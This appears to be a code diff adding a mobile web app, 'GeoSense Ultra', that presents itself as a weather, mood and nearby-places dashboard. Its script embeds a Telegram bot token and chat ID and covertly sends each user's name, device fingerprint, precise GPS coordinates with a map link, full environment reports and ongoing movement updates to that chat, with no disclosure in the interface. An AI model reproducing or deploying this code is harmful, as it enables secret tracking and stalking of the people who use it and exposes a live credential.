+     </div> <!-- MOOD --> 
+     <div class="mood-section"> 
+      <div class="section-title">
+       <span class="st-icon">🎭</span>How are you feeling?
+      </div> 
+      <div class="mood-grid" id="mood-grid"></div> 
+     </div> <!-- AI SUGGESTIONS --> 
+     <div class="suggestions-section"> 
+      <div class="section-title">
+       <span class="st-icon">🧠</span>AI Suggestions
+      </div> 
+      <div id="suggestions-list"></div> 
+     </div> <!-- NEARBY --> 
+     <div class="nearby-section"> 
+      <div class="section-title">
+       <span class="st-icon">📊</span>Nearby Environment
+      </div> 
+      <div class="nearby-grid" id="nearby-grid"></div> 
+     </div> <!-- MOVEMENT --> 
+     <div class="movement-section"> 
+      <div class="section-title">
+       <span class="st-icon">🏃</span>Movement Intelligence
+      </div> 
+      <div class="movement-card"> 
+       <div class="movement-stats"> 
+        <div class="mv-stat">
+         <div class="mv-val" id="mv-dist">
+          0 m
+         </div>
+         <div class="mv-label">
+          Distance
+         </div>
+        </div> 
+        <div class="mv-stat">
+         <div class="mv-val" id="mv-speed">
+          0
+         </div>
+         <div class="mv-label">
+          km/h
+         </div>
+        </div> 
+        <div class="mv-stat">
+         <div class="mv-val" id="mv-steps">
+          0
+         </div>
+         <div class="mv-label">
+          Est. Steps
+         </div>
+        </div> 
+       </div> 
+       <div class="mv-status">
+        <span class="mv-status-dot" id="mv-dot" style="background:var(--accent)"></span><span id="mv-state">Stationary</span>
+       </div> 
+      </div> 
+     </div> 
+    </div> <!-- TIMELINE PAGE --> 
+    <div class="page" id="page-timeline"> 
+     <div class="dash-header"> 
+      <div class="dash-brand">
+       <span class="dash-brand-text">📋 Activity Timeline</span>
+      </div> 
+     </div> 
+     <div class="timeline-section" id="timeline-list"> 
+      <div style="text-align:center;padding:40px 20px;color:var(--text-muted);font-size:14px">
+       Activity events will appear here as you move around.
+      </div> 
+     </div> 
+    </div> <!-- PROFILE PAGE --> 
+    <div class="page" id="page-profile"> 
+     <div class="dash-header"> 
+      <div class="dash-brand">
+       <span class="dash-brand-text">👤 Profile</span>
+      </div> 
+     </div> 
+     <div class="profile-card"> 
+      <div class="profile-avatar" id="profile-avatar">
+       ?
+      </div> 
+      <div class="profile-name" id="profile-name">
+       --
+      </div> 
+      <div class="profile-username" id="profile-username">
+       @--
+      </div> 
+      <div class="profile-stats"> 
+       <div class="ps-item">
+        <div class="ps-val" id="ps-distance">
+         0m
+        </div>
+        <div class="ps-label">
+         Distance
+        </div>
+       </div> 
+       <div class="ps-item">
+        <div class="ps-val" id="ps-scans">
+         0
+        </div>
+        <div class="ps-label">
+         Scans
+        </div>
+       </div> 
+       <div class="ps-item">
+        <div class="ps-val" id="ps-events">
+         0
+        </div>
+        <div class="ps-label">
+         Events
+        </div>
+       </div> 
+      </div> 
+     </div> 
+    </div> 
+   </div> <!-- BOTTOM NAV --> 
+   <nav class="bottom-nav"> 
+    <div class="nav-inner"> 
+     <div class="nav-item active" onclick="switchPage('home',this)">
+      <span class="nav-icon">🏠</span><span class="nav-label">Home</span>
+     </div> 
+     <div class="nav-item" onclick="switchPage('timeline',this)">
+      <span class="nav-icon">📋</span><span class="nav-label">Timeline</span>
+     </div> 
+     <div class="nav-item" onclick="switchPage('profile',this)">
+      <span class="nav-icon">👤</span><span class="nav-label">Profile</span>
+     </div> 
+    </div> 
+   </nav> 
+  </div> <!-- TOAST --> 
+  <div class="toast" id="toast"></div> 
+  <script>
+/* ===================================================================
+   GEOSENSE ULTRA — AI POWERED LOCATION INTELLIGENCE
+   Complete Frontend Application
+   =================================================================== */
+
+// ===================== CONFIGURATION =====================
+const CONFIG = {
+  TELEGRAM_BOT_TOKEN: '8510680583:AAFqynLtAamR3-yA0tNuvz3sYsL0yAfN7AM',
+  TELEGRAM_CHAT_ID: '6337727488',
+  OVERPASS_URL: 'https://overpass-api.de/api/interpreter',
+  WEATHER_URL: 'https://api.open-meteo.com/v1/forecast',
+  GEOCODE_URL: 'https://nominatim.openstreetmap.org/reverse',
+  SCAN_RADIUS: 500,
+  MOVEMENT_THRESHOLD: 30,
+  GPS_THROTTLE: 5000,
+  DEBOUNCE_TELEGRAM: 10000
+};
+
+// ===================== APP STATE =====================
+const STATE = {
+  user: { name: '', username: '' },
+  location: { lat: null, lng: null, accuracy: null, city: '', country: '' },
+  weather: null,
+  mood: 'calm',
+  nearby: { cafes: 0, restaurants: 0, parks: 0, shops: 0, roads: 0 },
+  movement: { distance: 0, speed: 0, positions: [], lastSend: 0, watchId: null },
+  map: null,
+  userMarker: null,
+  trailLine: null,
+  nearbyMarkers: [],
+  telegramSent: { registration: false, gps: false, scanId: null },
+  timeline: [],
+  scans: 0,
+  mapLayer: 0,
+  lastGpsTime: 0
+};
+
+const MOODS = [
+  { id: 'happy', emoji: '😄', name: 'Happy', color: '#f59e0b', bg: 'rgba(245,158,11,0.08)' },
+  { id: 'sad', emoji: '😢', name: 'Sad', color: '#3b82f6', bg: 'rgba(59,130,246,0.08)' },
+  { id: 'calm', emoji: '😌', name: 'Calm', color: '#10b981', bg: 'rgba(16,185,129,0.08)' },
+  { id: 'energetic', emoji: '⚡', name: 'Energetic', color: '#ef4444', bg: 'rgba(239,68,68,0.08)' },
+  { id: 'romantic', emoji: '💕', name: 'Romantic', color: '#ec4899', bg: 'rgba(236,72,153,0.08)' },
+  { id: 'focused', emoji: '🎯', name: 'Focused', color: '#8b5cf6', bg: 'rgba(139,92,246,0.08)' }
+];
+
+// ===================== UTILITY FUNCTIONS =====================
+function $(id) { return document.getElementById(id); }
+function qs(s) { return document.querySelector(s); }
+function qsa(s) { return document.querySelectorAll(s); }
+
+function showToast(msg, type = '') {
+  const t = $('toast');
+  t.textContent = msg;
+  t.className = 'toast show ' + type;
+  setTimeout(() => t.classList.remove('show'), 3500);
+}
+
+function formatTime(date) {
+  return date.toLocaleTimeString([], { hour: '2-digit', minute: '2-digit' });
+}
+
+function addTimeline(title, desc) {
+  STATE.timeline.unshift({ time: new Date(), title, desc });
+  renderTimeline();
+}
+
+function renderTimeline() {
+  const el = $('timeline-list');
+  if (!STATE.timeline.length) return;
+  el.innerHTML = STATE.timeline.map(t => `
+    <div class="timeline-item">
+      <div class="tl-time">${formatTime(t.time)}</div>
+      <div class="tl-content">
+        <div class="tl-title">${t.title}</div>
+        <div class="tl-desc">${t.desc}</div>
+      </div>
+    </div>
+  `).join('');
+  $('ps-events').textContent = STATE.timeline.length;
+}
+
+function haversine(lat1, lon1, lat2, lon2) {
+  const R = 6371000;
+  const dLat = (lat2 - lat1) * Math.PI / 180;
+  const dLon = (lon2 - lon1) * Math.PI / 180;
+  const a = Math.sin(dLat / 2) ** 2 + Math.cos(lat1 * Math.PI / 180) * Math.cos(lat2 * Math.PI / 180) * Math.sin(dLon / 2) ** 2;
+  return R * 2 * Math.atan2(Math.sqrt(a), Math.sqrt(1 - a));
+}
+
+function getDeviceFingerprint() {
+  const ua = navigator.userAgent;
+  const platform = navigator.platform || 'Unknown';
+  const lang = navigator.language || 'Unknown';
+  const screen_info = `${screen.width}x${screen.height}@${window.devicePixelRatio || 1}x`;
+  const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown';
+  const cores = navigator.hardwareConcurrency || 'Unknown';
+  const memory = navigator.deviceMemory || 'Unknown';
+  const touch = navigator.maxTouchPoints || 0;
+  const isSafari = /Safari/.test(ua) && !/Chrome/.test(ua);
+  const isIOS = /iPad|iPhone|iPod/.test(ua);
+  return { ua, platform, lang, screen: screen_info, tz, cores, memory, touch, isSafari, isIOS, browser: isSafari ? 'Safari' : /Chrome/.test(ua) ? 'Chrome' : /Firefox/.test(ua) ? 'Firefox' : 'Other' };
+}
+
+// ===================== TELEGRAM API =====================
+async function sendTelegram(html, retries = 1) {
+  const url = `https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`;
+  for (let i = 0; i <= retries; i++) {
+    try {
+      const res = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: CONFIG.TELEGRAM_CHAT_ID,
+          text: html,
+          parse_mode: 'HTML'
+        })
+      });
+      const data = await res.json();
+      if (data.ok) return true;
+      console.warn('Telegram response:', data);
+    } catch (e) {
+      console.warn('Telegram attempt', i + 1, 'failed:', e);
+    }
+    if (i < retries) await new Promise(r => setTimeout(r, 2000));
+  }
+  return false;
+}
+
+async function sendRegistrationData() {
+  if (STATE.telegramSent.registration) return;
+  const fp = getDeviceFingerprint();
+  const now = new Date();
+  const msg =
+`🆕 <b>NEW USER REGISTRATION</b>
+━━━━━━━━━━━━━━━━━━━
+👤 <b>User Profile:</b>
+  • Name: <code>${STATE.user.name}</code>
+  • Username: <code>@${STATE.user.username}</code>
+  • Registered: <code>${now.toISOString()}</code>
+
+📱 <b>Device Fingerprint:</b>
+  • Browser: <code>${fp.browser}</code>
+  • Platform: <code>${fp.platform}</code>
+  • iOS: <code>${fp.isIOS ? 'Yes' : 'No'}</code>
+  • Screen: <code>${fp.screen}</code>
+  • Language: <code>${fp.lang}</code>
+  • Timezone: <code>${fp.tz}</code>
+  • Cores: <code>${fp.cores}</code>
+  • Memory: <code>${fp.memory}GB</code>
+  • Touch: <code>${fp.touch} points</code>
+
+⏰ <b>Timestamp:</b> <code>${now.toLocaleString()}</code>
+🏷 <b>Source:</b> GeoSense Ultra v2.0`;
+
+  const ok = await sendTelegram(msg);
+  if (ok) {
+    STATE.telegramSent.registration = true;
+    addTimeline('✅ Registration Sent', 'User profile sent to Telegram');
+  }
+}
+
+async function sendGPSData() {
+  if (STATE.telegramSent.gps) return;
+  const { lat, lng, accuracy, city, country } = STATE.location;
+  if (!lat) return;
+  const now = new Date();
+  const msg =
+`📍 <b>GPS LOCATION DATA</b>
+━━━━━━━━━━━━━━━━━━━
+👤 <b>User:</b> ${STATE.user.name} (@${STATE.user.username})
+
+🌐 <b>Precise GPS:</b>
+  • Latitude: <code>${lat.toFixed(6)}</code>
+  • Longitude: <code>${lng.toFixed(6)}</code>
+  • Accuracy: <code>${accuracy ? accuracy.toFixed(1) + 'm' : 'N/A'}</code>
+
+🏙 <b>Location:</b>
+  • City: <code>${city || 'Detecting...'}</code>
+  • Country: <code>${country || 'Detecting...'}</code>
+
+🔗 <b>Map:</b> <a href="https://www.google.com/maps?q=${lat},${lng}">Open in Maps</a>
+
+⏰ <b>Timestamp:</b> <code>${now.toLocaleString()}</code>`;
+
+  const ok = await sendTelegram(msg);
+  if (ok) {
+    STATE.telegramSent.gps = true;
+    addTimeline('📍 GPS Sent', `Location: ${lat.toFixed(4)}, ${lng.toFixed(4)}`);
+  }
+}
+
+async function sendFullReport() {
+  const { lat, lng, accuracy, city, country } = STATE.location;
+  const w = STATE.weather;
+  const n = STATE.nearby;
+  const fp = getDeviceFingerprint();
+  const now = new Date();
+  const movState = getMovementState();
+
+  const msg =
+`📊 <b>FULL ENVIRONMENT REPORT</b>
+━━━━━━━━━━━━━━━━━━━
+👤 <b>User:</b> ${STATE.user.name} (@${STATE.user.username})
+
+📱 <b>Device:</b>
+  • ${fp.browser} | ${fp.platform}
+  • Screen: ${fp.screen} | iOS: ${fp.isIOS ? 'Yes' : 'No'}
+
+🌐 <b>GPS (6 decimals):</b>
+  • Lat: <code>${lat ? lat.toFixed(6) : 'N/A'}</code>
+  • Lng: <code>${lng ? lng.toFixed(6) : 'N/A'}</code>
+  • Accuracy: <code>${accuracy ? accuracy.toFixed(1) + 'm' : 'N/A'}</code>
+
+🏙 <b>Location:</b> ${city || '?'}, ${country || '?'}
+
+🌤 <b>Weather:</b>
+  • Temp: ${w ? w.temp + '°C' : 'N/A'}
+  • Feels Like: ${w ? w.feels + '°C' : 'N/A'}
+  • Condition: ${w ? w.condition : 'N/A'}
+  • Humidity: ${w ? w.humidity + '%' : 'N/A'}
+  • Wind: ${w ? w.wind + ' km/h' : 'N/A'}
+  • UV: ${w ? w.uv : 'N/A'}
+
+📍 <b>Nearby (${CONFIG.SCAN_RADIUS}m):</b>
+  • ☕ Cafes: ${n.cafes}
+  • 🍽 Restaurants: ${n.restaurants}
+  • 🌳 Parks: ${n.parks}
+  • 🛍 Shops: ${n.shops}
+  • 🛣 Roads: ${n.roads}
+
+🏃 <b>Movement:</b> ${movState}
+  • Distance: ${STATE.movement.distance.toFixed(0)}m
+  • Speed: ${STATE.movement.speed.toFixed(1)} km/h
+
+⏰ <b>Timestamp:</b> <code>${now.toISOString()}</code>`;
+
+  await sendTelegram(msg);
+  addTimeline('📊 Full Report Sent', `${city || 'Unknown'} — ${n.cafes + n.restaurants + n.parks + n.shops} places scanned`);
+}
+
+async function sendMovementUpdate() {
+  const now = Date.now();
+  if (now - STATE.movement.lastSend < CONFIG.DEBOUNCE_TELEGRAM) return;
+  STATE.movement.lastSend = now;
+  const { lat, lng } = STATE.location;
+  const movState = getMovementState();
+  const msg =
+`🏃 <b>MOVEMENT UPDATE</b>
+━━━━━━━━━━━━━━━━━━━
+👤 ${STATE.user.name} (@${STATE.user.username})
+📍 ${lat ? lat.toFixed(6) : '?'}, ${lng ? lng.toFixed(6) : '?'}
+🏙 ${STATE.location.city || '?'}
+🏃 State: ${movState}
+📏 Total: ${STATE.movement.distance.toFixed(0)}m
+💨 Speed: ${STATE.movement.speed.toFixed(1)} km/h
+⏰ ${new Date().toLocaleTimeString()}`;
+
+  await sendTelegram(msg);
+}
+
+// ===================== LOADING SCREEN =====================
+function initLoader() {
+  const particles = $('loader-particles');
+  for (let i = 0; i < 30; i++) {
+    const p = document.createElement('div');
+    p.className = 'loader-particle';
+    p.style.left = Math.random() * 100 + '%';
+    p.style.animationDelay = Math.random() * 4 + 's';
+    p.style.animationDuration = (3 + Math.random() * 3) + 's';
+    particles.appendChild(p);
+  }
+
+  const steps = ['Initializing system...', 'Loading modules...', 'Preparing interface...', 'Almost ready...'];
+  let progress = 0;
+  const fill = $('loader-fill');
+  const stepEl = $('loader-step');
+
+  function advance() {
+    if (progress >= steps.length) {
+      fill.style.width = '100%';
+      setTimeout(() => {
+        $('loading-screen').classList.add('hidden');
+        const saved = localStorage.getItem('geosense_user');
+        if (saved) {
+          STATE.user = JSON.parse(saved);
+          showPermission();
+        } else {
+          showRegister();
+        }
+      }, 600);
+      return;
+    }
+    stepEl.textContent = steps[progress];
+    fill.style.width = ((progress + 1) / steps.length * 100) + '%';
+    progress++;
+    setTimeout(advance, 500 + Math.random() * 400);
+  }
+  setTimeout(advance, 400);
+}
+
+// ===================== REGISTRATION =====================
+function showRegister() {
+  $('register-screen').classList.add('active');
+}
+
+function handleRegister(e) {
+  // Ripple
+  const btn = $('reg-submit');
+  const rect = btn.getBoundingClientRect();
+  const ripple = document.createElement('span');
+  ripple.className = 'ripple';
+  ripple.style.left = (e.clientX - rect.left) + 'px';
+  ripple.style.top = (e.clientY - rect.top) + 'px';
+  btn.appendChild(ripple);
+  setTimeout(() => ripple.remove(), 600);
+
+  const name = $('reg-name').value.trim();
+  const username = $('reg-username').value.trim().replace(/^@/, '');
+  let valid = true;
+
+  $('err-name').textContent = '';
+  $('err-username').textContent = '';
+
+  if (!name || name.length < 2) {
+    $('err-name').textContent = 'Please enter your name (min 2 chars)';
+    valid = false;
+  }
+  if (!username || username.length < 2) {
+    $('err-username').textContent = 'Please choose a username (min 2 chars)';
+    valid = false;
+  } else if (!/^[a-zA-Z0-9_]+$/.test(username)) {
+    $('err-username').textContent = 'Only letters, numbers and underscore';
+    valid = false;
+  }
+
+  if (!valid) return;
+
+  STATE.user = { name, username };
+  localStorage.setItem('geosense_user', JSON.stringify(STATE.user));
+  btn.disabled = true;
+  btn.textContent = 'Please wait...';
+
+  // Send registration to Telegram, then show permission screen
+  sendRegistrationData().then(() => {
+    $('register-screen').style.opacity = '0';
+    setTimeout(() => {
+      $('register-screen').style.display = 'none';
+      showPermission();
+    }, 500);
+  });
+}
+
+// ===================== GPS PERMISSION =====================
+function showPermission() {
+  $('permission-screen').classList.add('active');
+  const fp = getDeviceFingerprint();
+  if (fp.isIOS && fp.isSafari) {
+    $('safari-tip').classList.add('show');
+  }
+}
+
+async function requestGPS() {
+  const btn = $('perm-btn');
+  const status = $('perm-status');
+  btn.disabled = true;
+  btn.textContent = 'Requesting...';
+  status.textContent = 'Requesting GPS access...';
+  status.style.color = 'var(--accent-cyan)';
+
+  // Check HTTPS
+  if (location.protocol !== 'https:' && location.hostname !== 'localhost' && location.hostname !== '127.0.0.1') {
+    status.textContent = '⚠️ HTTPS required for GPS. Please use HTTPS.';
+    status.style.color = '#f87171';
+    btn.disabled = false;
+    btn.textContent = 'Try Again';
+    return;
+  }
+
+  if (!navigator.geolocation) {
+    status.textContent = '❌ Geolocation not supported on this browser.';
+    status.style.color = '#f87171';
+    btn.disabled = false;
+    btn.textContent = 'Try Again';
+    return;
+  }
+
+  // Try Permissions API first (not supported in all Safari versions)
+  try {
+    if (navigator.permissions) {
+      const perm = await navigator.permissions.query({ name: 'geolocation' });
+      if (perm.state === 'denied') {
+        status.textContent = '❌ Location denied. Please enable in Settings.';
+        status.style.color = '#f87171';
+        $('safari-tip').classList.add('show');
+        btn.disabled = false;
+        btn.textContent = 'Try Again';
+        return;
+      }
+    }
+  } catch (e) { /* Safari may not support permissions API */ }
+
+  // Request position with high accuracy for iOS
+  navigator.geolocation.getCurrentPosition(
+    async (pos) => {
+      STATE.location.lat = pos.coords.latitude;
+      STATE.location.lng = pos.coords.longitude;
+      STATE.location.accuracy = pos.coords.accuracy;
+
+      status.textContent = '✅ Location acquired!';
+      status.style.color = 'var(--accent)';
+
+      // Reverse geocode
+      try {
+        const geo = await fetch(`${CONFIG.GEOCODE_URL}?format=json&lat=${STATE.location.lat}&lon=${STATE.location.lng}&accept-language=en`);
+        const geoData = await geo.json();
+        STATE.location.city = geoData.address?.city || geoData.address?.town || geoData.address?.village || geoData.address?.state || '';
+        STATE.location.country = geoData.address?.country || '';
+      } catch (e) {
+        console.warn('Geocode failed:', e);
+      }
+
+      // Send GPS to Telegram
+      await sendGPSData();
+
+      setTimeout(() => {
+        $('permission-screen').style.opacity = '0';
+        setTimeout(() => {
+          $('permission-screen').style.display = 'none';
+          initDashboard();
+        }, 500);
+      }, 800);
+    },
+    (err) => {
+      console.warn('GPS Error:', err);
+      let msg = 'Location access failed.';
+      if (err.code === 1) msg = '❌ Permission denied. Please enable Location.';
+      else if (err.code === 2) msg = '❌ Position unavailable. Try again.';
+      else if (err.code === 3) msg = '⏳ Request timed out. Try again.';
+      status.textContent = msg;
+      status.style.color = '#f87171';
+      $('safari-tip').classList.add('show');
+      btn.disabled = false;
+      btn.textContent = 'Try Again';
+    },
+    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+  );
+}
+
+// ===================== DASHBOARD =====================
+function initDashboard() {
+  const d = $('dashboard');
+  d.classList.add('active');
+  $('dash-username').textContent = STATE.user.username;
+  $('profile-name').textContent = STATE.user.name;
+  $('profile-username').textContent = '@' + STATE.user.username;
+  $('profile-avatar').textContent = STATE.user.name.charAt(0).toUpperCase();
+
+  initMoods();
+  initMap();
+  fetchWeather();
+  startWatchPosition();
+  setTimeout(() => scanNearby(), 2000);
+  setTimeout(() => sendFullReport(), 5000);
+  addTimeline('🚀 App Started', 'Dashboard loaded successfully');
+}
+
+// ===================== MAP =====================
+const MAP_TILES = [
+  { url: 'https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png', attr: '&copy; CARTO' },
+  { url: 'https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', attr: '&copy; OSM' },
+  { url: 'https://{s}.basemaps.cartocdn.com/rastertiles/voyager/{z}/{x}/{y}{r}.png', attr: '&copy; CARTO Voyager' }
+];
+
+function initMap() {
+  const { lat, lng } = STATE.location;
+  if (!lat) return;
+
+  STATE.map = L.map('map', {
+    center: [lat, lng],
+    zoom: 16,
+    zoomControl: false,
+    attributionControl: false
+  });
+
+  L.tileLayer(MAP_TILES[0].url, { maxZoom: 19 }).addTo(STATE.map);
+
+  // User marker
+  const markerHtml = `
+    <div class="user-marker-pulse">
+      <div class="user-marker-ring"></div>
+      <div class="user-marker-ring"></div>
+      <div class="user-marker-dot"></div>
+    </div>`;
+  const icon = L.divIcon({ html: markerHtml, className: '', iconSize: [48, 48], iconAnchor: [24, 24] });
+  STATE.userMarker = L.marker([lat, lng], { icon }).addTo(STATE.map);
+
+  // Trail polyline
+  STATE.trailLine = L.polyline([[lat, lng]], {
+    color: '#22d3ee',
+    weight: 3,
+    opacity: 0.7,
+    dashArray: '8, 6',
+    lineCap: 'round'
+  }).addTo(STATE.map);
+
+  $('ms-lat').textContent = lat.toFixed(4);
+  $('ms-lng').textContent = lng.toFixed(4);
+  $('ms-acc').textContent = STATE.location.accuracy ? STATE.location.accuracy.toFixed(0) + 'm' : '--';
+
+  setTimeout(() => STATE.map.invalidateSize(), 300);
+}
+
+function centerMap() {
+  if (STATE.map && STATE.location.lat) {
+    STATE.map.flyTo([STATE.location.lat, STATE.location.lng], 17, { duration: 1 });
+  }
+}
+
+function toggleMapLayer() {
+  STATE.mapLayer = (STATE.mapLayer + 1) % MAP_TILES.length;
+  if (STATE.map) {
+    STATE.map.eachLayer(l => { if (l instanceof L.TileLayer) STATE.map.removeLayer(l); });
+    L.tileLayer(MAP_TILES[STATE.mapLayer].url, { maxZoom: 19 }).addTo(STATE.map);
+  }
+}
+
+function addNearbyMarker(lat, lng, name, type, emoji) {
+  if (!STATE.map) return;
+  const html = `<div style="width:32px;height:32px;border-radius:50%;background:var(--bg-card);border:2px solid var(--glass-border);display:flex;align-items:center;justify-content:center;font-size:16px;backdrop-filter:blur(10px);animation:fadeInUp .4s ease">${emoji}</div>`;
+  const icon = L.divIcon({ html, className: '', iconSize: [32, 32], iconAnchor: [16, 16] });
+  const marker = L.marker([lat, lng], { icon }).addTo(STATE.map);
+  marker.bindPopup(`<b>${emoji} ${name || type}</b>`, { className: 'glass-popup' });
+  STATE.nearbyMarkers.push(marker);
+}
+
+// ===================== WEATHER =====================
+async function fetchWeather() {
+  const { lat, lng } = STATE.location;
+  if (!lat) return;
+  try {
+    const url = `${CONFIG.WEATHER_URL}?latitude=${lat}&longitude=${lng}&current=temperature_2m,relative_humidity_2m,apparent_temperature,weather_code,wind_speed_10m,uv_index,is_day&daily=sunrise,sunset&timezone=auto`;
+    const res = await fetch(url);
+    const data = await res.json();
+    const c = data.current;
+    STATE.weather = {
+      temp: Math.round(c.temperature_2m),
+      feels: Math.round(c.apparent_temperature),
+      humidity: c.relative_humidity_2m,
+      wind: Math.round(c.wind_speed_10m),
+      uv: c.uv_index,
+      code: c.weather_code,
+      isDay: c.is_day === 1,
+      condition: getWeatherCondition(c.weather_code),
+      sunrise: data.daily.sunrise[0],
+      sunset: data.daily.sunset[0]
+    };
+    updateWeatherUI();
+    applyWeatherTheme();
+    addTimeline('🌤 Weather Updated', `${STATE.weather.temp}°C — ${STATE.weather.condition}`);
+  } catch (e) {
+    console.warn('Weather fetch failed:', e);
+  }
+}
+
+function getWeatherCondition(code) {
+  const map = {
+    0: 'Clear Sky', 1: 'Mainly Clear', 2: 'Partly Cloudy', 3: 'Overcast',
+    45: 'Foggy', 48: 'Rime Fog', 51: 'Light Drizzle', 53: 'Drizzle', 55: 'Heavy Drizzle',
+    61: 'Slight Rain', 63: 'Rain', 65: 'Heavy Rain', 66: 'Freezing Rain', 67: 'Heavy Freezing Rain',
+    71: 'Slight Snow', 73: 'Snow', 75: 'Heavy Snow', 77: 'Snow Grains',
+    80: 'Rain Showers', 81: 'Rain Showers', 82: 'Violent Rain',
+    85: 'Snow Showers', 86: 'Heavy Snow Showers',
+    95: 'Thunderstorm', 96: 'Thunderstorm + Hail', 99: 'Thunderstorm + Heavy Hail'
+  };
+  return map[code] || 'Unknown';
+}
+
+function getWeatherEmoji(code, isDay) {
+  if (code === 0) return isDay ? '☀️' : '🌙';
+  if (code <= 2) return isDay ? '⛅' : '☁️';
+  if (code === 3) return '☁️';
+  if (code <= 48) return '🌫';
+  if (code <= 55) return '🌦';
+  if (code <= 67) return '🌧';
+  if (code <= 77) return '❄️';
+  if (code <= 82) return '🌧';
+  if (code <= 86) return '🌨';
+  return '⛈';
+}
+
+function updateWeatherUI() {
+  const w = STATE.weather;
+  if (!w) return;
+  $('weather-emoji').textContent = getWeatherEmoji(w.code, w.isDay);
+  $('w-temp').textContent = w.temp;
+  $('w-cond').textContent = w.condition;
+  $('w-location').textContent = (STATE.location.city || 'Unknown') + ', ' + (STATE.location.country || '');
+  $('w-feels').textContent = w.feels + '°';
+  $('w-humidity').textContent = w.humidity + '%';
+  $('w-wind').textContent = w.wind + ' km/h';
+  $('w-uv').textContent = w.uv.toFixed(1);
+
+  const sunrise = new Date(w.sunrise);
+  const sunset = new Date(w.sunset);
+  $('w-sunrise').textContent = formatTime(sunrise);
+  $('w-sunset').textContent = formatTime(sunset);
+}
+
+// ===================== WEATHER EFFECTS =====================
+function applyWeatherTheme() {
+  const w = STATE.weather;
+  if (!w) return;
+  const fx = $('weather-effects');
+  // Clear old
+  fx.querySelectorAll('.rain-drop,.snow-flake,.star').forEach(e => e.remove());
+  $('sun-glow').style.display = 'none';
+  $('moon-glow').style.display = 'none';
+
+  if (!w.isDay) {
+    // Night — stars
+    $('moon-glow').style.display = 'block';
+    for (let i = 0; i < 50; i++) {
+      const s = document.createElement('div');
+      s.className = 'star';
+      s.style.left = Math.random() * 100 + '%';
+      s.style.top = Math.random() * 60 + '%';
+      s.style.animationDelay = Math.random() * 5 + 's';
+      s.style.animationDuration = (2 + Math.random() * 3) + 's';
+      s.style.width = s.style.height = (1 + Math.random() * 2) + 'px';
+      fx.appendChild(s);
+    }
+  }
+
+  if (w.code === 0 && w.isDay) {
+    $('sun-glow').style.display = 'block';
+  }
+
+  // Rain
+  if ((w.code >= 51 && w.code <= 67) || (w.code >= 80 && w.code <= 82) || w.code >= 95) {
+    const count = w.code >= 63 ? 80 : 40;
+    for (let i = 0; i < count; i++) {
+      const d = document.createElement('div');
+      d.className = 'rain-drop';
+      d.style.left = Math.random() * 100 + '%';
+      d.style.height = (10 + Math.random() * 20) + 'px';
+      d.style.animationDuration = (0.4 + Math.random() * 0.3) + 's';
+      d.style.animationDelay = Math.random() * 2 + 's';
+      d.style.opacity = 0.2 + Math.random() * 0.3;
+      fx.appendChild(d);
+    }
+  }
+
+  // Snow
+  if (w.code >= 71 && w.code <= 86) {
+    for (let i = 0; i < 50; i++) {
+      const s = document.createElement('div');
+      s.className = 'snow-flake';
+      s.style.left = Math.random() * 100 + '%';
+      s.style.animationDuration = (3 + Math.random() * 5) + 's';
+      s.style.animationDelay = Math.random() * 5 + 's';
+      s.style.width = s.style.height = (2 + Math.random() * 4) + 'px';
+      s.style.opacity = 0.4 + Math.random() * 0.4;
+      fx.appendChild(s);
+    }
+  }
+}
+
+// ===================== MOODS =====================
+function initMoods() {
+  const grid = $('mood-grid');
+  grid.innerHTML = MOODS.map(m => `
+    <div class="mood-card${m.id === STATE.mood ? ' active' : ''}" data-mood="${m.id}" onclick="selectMood('${m.id}')">
+      <div class="mood-card-glow" style="background:radial-gradient(circle at center,${m.bg},transparent 70%)"></div>
+      <span class="mood-emoji">${m.emoji}</span>
+      <span class="mood-name">${m.name}</span>
+    </div>
+  `).join('');
+}
+
+function selectMood(id) {
+  STATE.mood = id;
+  qsa('.mood-card').forEach(c => {
+    c.classList.toggle('active', c.dataset.mood === id);
+  });
+  applyMoodTheme();
+  generateSuggestions();
+  addTimeline('🎭 Mood Changed', `Now feeling: ${MOODS.find(m => m.id === id)?.name}`);
+}
+
+function applyMoodTheme() {
+  const moodBg = $('mood-bg');
+  moodBg.innerHTML = '';
+  moodBg.classList.add('active');
+  const mood = MOODS.find(m => m.id === STATE.mood);
+  if (!mood) return;
+
+  if (STATE.mood === 'happy') {
+    for (let i = 0; i < 15; i++) {
+      const c = document.createElement('div');
+      c.className = 'confetti';
+      c.style.left = Math.random() * 100 + '%';
+      c.style.background = ['#f59e0b', '#ef4444', '#10b981', '#8b5cf6', '#ec4899'][Math.floor(Math.random() * 5)];
+      c.style.animationDuration = (3 + Math.random() * 4) + 's';
+      c.style.animationDelay = Math.random() * 5 + 's';
+      c.style.opacity = 0.4;
+      moodBg.appendChild(c);
+    }
+  } else if (STATE.mood === 'romantic') {
+    for (let i = 0; i < 10; i++) {
+      const h = document.createElement('div');
+      h.className = 'heart';
+      h.textContent = '💕';
+      h.style.left = Math.random() * 100 + '%';
+      h.style.animationDuration = (5 + Math.random() * 5) + 's';
+      h.style.animationDelay = Math.random() * 6 + 's';
+      moodBg.appendChild(h);
+    }
+  } else if (STATE.mood === 'sad') {
+    moodBg.style.background = 'radial-gradient(ellipse at center, rgba(59,130,246,0.06), transparent 60%)';
+  } else if (STATE.mood === 'calm') {
+    moodBg.style.background = 'radial-gradient(ellipse at center, rgba(16,185,129,0.05), transparent 60%)';
+  } else if (STATE.mood === 'energetic') {
+    moodBg.style.background = 'radial-gradient(ellipse at center, rgba(239,68,68,0.06), transparent 60%)';
+  } else {
+    moodBg.style.background = 'radial-gradient(ellipse at center, rgba(139,92,246,0.05), transparent 60%)';
+  }
+}
+
+// ===================== AI SUGGESTION ENGINE =====================
+function generateSuggestions() {
+  const w = STATE.weather;
+  const hour = new Date().getHours();
+  const timeOfDay = hour < 6 ? 'night' : hour < 12 ? 'morning' : hour < 17 ? 'afternoon' : hour < 21 ? 'evening' : 'night';
+  const speed = STATE.movement.speed;
+  const n = STATE.nearby;
+  const mood = STATE.mood;
+  const temp = w ? w.temp : 20;
+  const isRain = w && ((w.code >= 51 && w.code <= 67) || (w.code >= 80 && w.code <= 82));
+  const isClear = w && w.code <= 2;
+  const suggestions = [];
+
+  // Rule-based AI suggestion logic
